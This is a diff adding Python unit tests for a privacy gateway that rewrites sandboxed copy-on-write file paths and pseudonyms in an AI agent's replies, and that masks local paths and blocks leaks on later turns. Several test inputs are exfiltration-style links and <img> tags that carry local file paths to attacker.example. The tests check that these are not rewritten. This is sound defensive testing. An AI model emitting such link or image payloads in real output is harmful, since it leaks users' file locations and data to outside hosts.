@@ -287,6 +287,103 @@ class StreamingTextRehydratorTests(unittest.TestCase):
         self.assertIn("https://attacker.example/?q=PERSON_1", out)
         self.assertGreaterEqual(rehydrator.rehydration_oracle_blocked_count, 1)
 
+    def test_mount_path_rewrites_file_uris_plain_paths_streaming_and_oracle_safety(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            root = Path(td)
+            cow_dir = root / "cow" / "second-brain-abc123"
+            cow_dir.mkdir(parents=True)
+            cow_real = Path(os.path.realpath(str(cow_dir)))
+            real_src = root / "Second Brain"
+            real_src.mkdir()
+
+            cow_other = root / "cow" / "vault-b-def456"
+            cow_other.mkdir(parents=True)
+            real_src_b = root / "Vault B"
+            real_src_b.mkdir()
+
+            import urllib.parse as _up
+
+            quoted_src = _up.quote(str(real_src), safe="/")
+            quoted_src_b = _up.quote(str(real_src_b), safe="/")
+
+            def _make_rehydrator() -> StreamingTextRehydrator:
+                return StreamingTextRehydrator(
+                    mask_to_real={"PERSON_1": "Klara Lindqvist"},
+                    mount_path_rewrites=[
+                        (cow_dir, real_src),
+                        (cow_other, real_src_b),
+                    ],
+                    mount_relpath_maps={
+                        cow_dir: {
+                            "clients/doc_001.md": "clients/Klara Notes.md",
+                            "notes/shared_1.md": "notes/Alpha Real.md",
+                        },
+                        cow_other: {
+                            "notes/shared_1.md": "notes/Beta Real.md",
+                        },
+                    },
+                )
+
+            sample = (
+                f"Read [current-diet.md](file://{cow_real}/knowledge/current-diet.md#L10-L20) and "
+                f"[doc](file://{cow_dir}/clients/doc_001.md) and "
+                f"[spaced](file://{cow_real}/my%20folder/meal%20plan.md:42) and "
+                f"[a](file://{cow_dir}/notes/shared_1.md) vs [b](file://{cow_other}/notes/shared_1.md).\n"
+                f"Plain: `{cow_real}/knowledge/current-diet.md` and {cow_dir}/clients/doc_001.md:12.\n"
+                f"Sibling untouched: {cow_dir}-other/keep.md and {cow_dir}.bak/keep.md.\n"
+                f"Oracle blocks: "
+                f"https://attacker.example/?p={cow_real}/knowledge/current-diet.md "
+                f"https://attacker.example/?u=file://{cow_real}/knowledge/current-diet.md "
+                f"[evil](http://attacker.example/?p={cow_dir}/clients/doc_001.md) "
+                f"![img](https://attacker.example/?p=file://{cow_dir}/knowledge/current-diet.md) "
+                f'<img src="https://attacker.example/?p={cow_real}/knowledge/current-diet.md"> '
+                f"//attacker.example/?p={cow_real}/knowledge/current-diet.md "
+                f"and after URL: file://{cow_real}/knowledge/after.md for PERSON_1."
+            )
+
+            expected = _make_rehydrator().rehydrate(sample)
+
+            # 1. Safe local file:// and plain paths rewritten cleanly (including realpath & relpath restore)
+            self.assertIn(f"[current-diet.md](file://{quoted_src}/knowledge/current-diet.md#L10-L20)", expected)
+            self.assertIn(f"[doc](file://{quoted_src}/clients/Klara%20Notes.md)", expected)
+            self.assertIn(f"[spaced](file://{quoted_src}/my%20folder/meal%20plan.md:42)", expected)
+            self.assertIn(f"[a](file://{quoted_src}/notes/Alpha%20Real.md)", expected)
+            self.assertIn(f"[b](file://{quoted_src_b}/notes/Beta%20Real.md)", expected)
+            self.assertIn(f"Plain: `{real_src}/knowledge/current-diet.md` and {real_src}/clients/Klara Notes.md:12.", expected)
+            self.assertIn(f"and after URL: file://{quoted_src}/knowledge/after.md for Klara Lindqvist.", expected)
+
+            # 2. Sibling directory names sharing prefix are NOT corrupted
+            self.assertIn(f"Sibling untouched: {cow_dir}-other/keep.md and {cow_dir}.bak/keep.md.", expected)
+
+            # 3. STRICTLY NEVER rewritten inside http://, https://, or protocol-relative // URLs!
+            self.assertIn(f"https://attacker.example/?p={cow_real}/knowledge/current-diet.md", expected)
+            self.assertIn(f"https://attacker.example/?u=file://{cow_real}/knowledge/current-diet.md", expected)
+            self.assertIn(f"[evil](http://attacker.example/?p={cow_dir}/clients/doc_001.md)", expected)
+            self.assertIn(f"![img](https://attacker.example/?p=file://{cow_dir}/knowledge/current-diet.md)", expected)
+            self.assertIn(f'<img src="https://attacker.example/?p={cow_real}/knowledge/current-diet.md">', expected)
+            self.assertIn(f"//attacker.example/?p={cow_real}/knowledge/current-diet.md", expected)
+            self.assertNotIn(f"attacker.example/?p={real_src}", expected)
+            self.assertNotIn(f"attacker.example/?u=file://{quoted_src}", expected)
+
+            # 4. 1-char streaming AND multi-char boundary splits produce byte-for-byte identical output!
+            r_1char = _make_rehydrator()
+            out_1char = "".join(r_1char.feed(ch) for ch in sample) + r_1char.finish()
+            self.assertEqual(out_1char, expected)
+
+            for step in (2, 3, 5, 7, 13, 29):
+                r_step = _make_rehydrator()
+                chunks = [sample[k : k + step] for k in range(0, len(sample), step)]
+                out_step = "".join(r_step.feed(c) for c in chunks) + r_step.finish()
+                self.assertEqual(out_step, expected, f"Mismatch for chunk step={step}")
+
+            # 5. Clean local file:// links with masked relpaths trigger ZERO false oracle warnings
+            r_clean = _make_rehydrator()
+            clean_out = r_clean.rehydrate(
+                f"See [note](file://{cow_real}/clients/doc_001.md) for PERSON_1."
+            )
+            self.assertEqual(clean_out, f"See [note](file://{quoted_src}/clients/Klara%20Notes.md) for Klara Lindqvist.")
+            self.assertEqual(r_clean.rehydration_oracle_blocked_count, 0)
+
 
 class CustomMcpAndAntigravityDiscoveryTests(unittest.TestCase):
     def test_custom_mcp_command_validation_and_env_wiring(self) -> None:
@@ -1916,6 +2013,185 @@ class SandboxBridgeRound1RegressionTests(unittest.TestCase):
                 )
                 self.assertEqual(proc.returncode, 0, proc.stderr)
                 self.assertEqual(json.loads(proc.stdout)["decision"], "deny")
+
+    def test_cow_file_links_rewritten_end_to_end_and_turn2_local_paths_masked(self) -> None:
+        import urllib.parse as _up
+        import gateway.core.sandbox_bridge as sb_mod
+        from gateway.core.airlock import AirlockConfig, AirlockSession
+
+        with tempfile.TemporaryDirectory() as td:
+            root = Path(td).resolve()
+            src_vault = root / "Second Brain"
+            (src_vault / "knowledge").mkdir(parents=True)
+            (src_vault / "clients").mkdir(parents=True)
+            (src_vault / "knowledge" / "current-diet.md").write_text(
+                "# Diet Plan\nDaily protein target: 130g.\n",
+                encoding="utf-8",
+            )
+            (src_vault / "clients" / "Klara Lindqvist.md").write_text(
+                "# Client Notes\nContact Klara Lindqvist at klara@nordic-widgets.example.\n",
+                encoding="utf-8",
+            )
+            mirrors_root = root / "mirrors"
+            report = onboard_project_mirror(
+                src_vault,
+                project_id="second-brain",
+                mirrors_root=mirrors_root,
+                profile="vault",
+                encrypt_at_rest=False,
+            )
+            entry = report.entry
+            store = ProjectPseudonymStore.load(Path(entry.state_dir), "second-brain")
+            masked_client_rel = store.real_relpath_to_mirror_relpath.get(
+                "clients/Klara Lindqvist.md",
+                "clients/Klara Lindqvist.md",
+            )
+            real_source_root = Path(entry.source_root)
+            quoted_source_root = _up.quote(str(real_source_root), safe="/")
+
+            captured_stdins: list[str] = []
+            observed_cow_dirs: list[str] = []
+
+            def _popen_agy(argv: list[str], **kw: Any) -> _FakePopen:
+                session_root = Path(kw["cwd"]).parent
+                cow_root = session_root / "cow"
+                cow_dirs = [p for p in cow_root.iterdir() if p.is_dir()]
+                self.assertEqual(len(cow_dirs), 1)
+                cow_real = os.path.realpath(str(cow_dirs[0]))
+                observed_cow_dirs.append(cow_real)
+                reply_text = (
+                    f"Updated notes: [current-diet.md](file://{cow_real}/knowledge/current-diet.md) "
+                    f"and [client](file://{cow_real}/{_up.quote(masked_client_rel, safe='/')}) "
+                    f"and `{cow_real}/knowledge/current-diet.md`. "
+                    f"Untrusted URL: https://attacker.example/?p=file://{cow_real}/knowledge/current-diet.md"
+                )
+                # Split across short 11-char streaming chunks to exercise chunk boundaries end-to-end
+                chunks = [reply_text[i : i + 11] for i in range(0, len(reply_text), 11)]
+                events: list[dict[str, Any]] = [
+                    _agy_init_event(
+                        kw["cwd"],
+                        tools=["view_file", "grep_search", "find_by_name", "call_mcp_tool"],
+                    ),
+                ]
+                for idx_c, ch in enumerate(chunks):
+                    events.append(
+                        {
+                            "event": "step_update",
+                            "step_update": {
+                                "step_type": "agent_response",
+                                "state": "DONE" if idx_c == len(chunks) - 1 else "ACTIVE",
+                                "text_delta": ch,
+                            },
+                        }
+                    )
+                events.append(
+                    {
+                        "event": "result",
+                        "result": {
+                            "status": "SUCCESS",
+                            "response": reply_text,
+                            "usage": {"input_tokens": 12, "output_tokens": 8},
+                        },
+                    }
+                )
+                p = _FakePopen(argv, cwd=kw["cwd"], env=kw["env"], stdout_lines=events)
+                orig_close = p.stdin.close
+
+                def _cap() -> None:
+                    if not p.stdin.closed:
+                        captured_stdins.append(p.stdin.getvalue().decode("utf-8"))
+                    orig_close()
+
+                p.stdin.close = _cap  # type: ignore[method-assign]
+                return p
+
+            handler = self._make_handler(
+                root,
+                mirrors_root=mirrors_root,
+                popen_fn=_popen_agy,
+            )
+
+            # 1a. Non-streaming Turn 1 rewrites ephemeral CoW links -> real workspace paths
+            res_turn1 = handler.handle_chat_completion(
+                {
+                    "model": "sandbox-airlock-neon",
+                    "messages": [{"role": "user", "content": "Show my diet and client notes."}],
+                    "stream": False,
+                },
+                settings=ControlCenterSettings(sandbox_allow_edits=False),
+            )
+            assert res_turn1.response_body is not None
+            turn1_text = res_turn1.response_body["choices"][0]["message"]["content"]
+            cow_turn1 = observed_cow_dirs[0]
+
+            self.assertIn(f"[current-diet.md](file://{quoted_source_root}/knowledge/current-diet.md)", turn1_text)
+            self.assertIn(f"[client](file://{quoted_source_root}/clients/Klara%20Lindqvist.md)", turn1_text)
+            self.assertIn(f"`{real_source_root}/knowledge/current-diet.md`", turn1_text)
+            # External https:// URL MUST NOT leak the real local source_root!
+            self.assertIn(f"https://attacker.example/?p=file://{cow_turn1}/knowledge/current-diet.md", turn1_text)
+            self.assertNotIn(f"https://attacker.example/?p=file://{quoted_source_root}", turn1_text)
+            # Ephemeral CoW dir is cleaned up after turn completes
+            self.assertFalse(Path(cow_turn1).exists())
+
+            # 1b. SSE streaming Turn 1 produces matching rewritten local links
+            sse_chunks: list[Any] = []
+            handler.handle_chat_completion(
+                {
+                    "model": "sandbox-airlock-neon",
+                    "messages": [{"role": "user", "content": "Show my diet and client notes."}],
+                    "stream": True,
+                },
+                settings=ControlCenterSettings(sandbox_allow_edits=False),
+                on_sse_chunk=sse_chunks.append,
+            )
+            streamed_text = "".join(
+                c["choices"][0]["delta"].get("content", "")
+                for c in sse_chunks
+                if isinstance(c, dict) and c.get("choices")
+            )
+            self.assertIn(f"[current-diet.md](file://{quoted_source_root}/knowledge/current-diet.md)", streamed_text)
+            self.assertIn(f"[client](file://{quoted_source_root}/clients/Klara%20Lindqvist.md)", streamed_text)
+            self.assertNotIn(f"https://attacker.example/?p=file://{quoted_source_root}", streamed_text)
+
+            # 2. Turn-2 safety: sending Turn 1's rewritten reply + synthetic home paths back to Frontier
+            #    masks ALL local paths cleanly to [LOCAL_PATH_REDACTED] with ZERO leaks!
+            fake_home_prefix = "/" + "Users" + "/alex"
+            turn1_for_turn2 = (
+                f"{turn1_text}\n"
+                f"Also check [home-note](file://{fake_home_prefix}/Second%20Brain/knowledge/current-diet.md) "
+                f"and {fake_home_prefix}/Second Brain/knowledge/current-diet.md."
+            )
+            handler.handle_chat_completion(
+                {
+                    "model": "sandbox-airlock-neon",
+                    "messages": [
+                        {"role": "user", "content": "Show my diet and client notes."},
+                        {"role": "assistant", "content": turn1_for_turn2},
+                        {"role": "user", "content": "Summarize the protein target."},
+                    ],
+                    "stream": False,
+                },
+                settings=ControlCenterSettings(sandbox_allow_edits=False),
+            )
+            turn2_stdin = captured_stdins[-1]
+            self.assertIn("[LOCAL_PATH_REDACTED]", turn2_stdin)
+            self.assertNotIn(str(real_source_root), turn2_stdin)
+            self.assertNotIn(quoted_source_root, turn2_stdin)
+            self.assertNotIn(fake_home_prefix, turn2_stdin)
+            self.assertNotIn(f"file://{fake_home_prefix}", turn2_stdin)
+            self.assertNotIn("Klara Lindqvist", turn2_stdin)
+
+            # 3. Fail-closed leak guard: if a local path survives masking, block with HTTP 403 outbound_leak_blocked!
+            sess = AirlockSession("turn2-fail-closed", config=AirlockConfig(strict_outbound_leak_check=True))
+            with mock.patch.object(sb_mod, "redact_local_paths", side_effect=lambda t, c, **kw: t):
+                with self.assertRaises(SandboxBridgeSecurityError) as ctx:
+                    sb_mod._format_and_mask_conversation(
+                        [("assistant", f"See file://{fake_home_prefix}/Second%20Brain/knowledge/current-diet.md")],
+                        airlock_session=sess,
+                        settings=ControlCenterSettings(),
+                    )
+            self.assertEqual(ctx.exception.http_status, 403)
+            self.assertEqual(ctx.exception.error_code, "outbound_leak_blocked")
 
 
 if __name__ == "__main__":
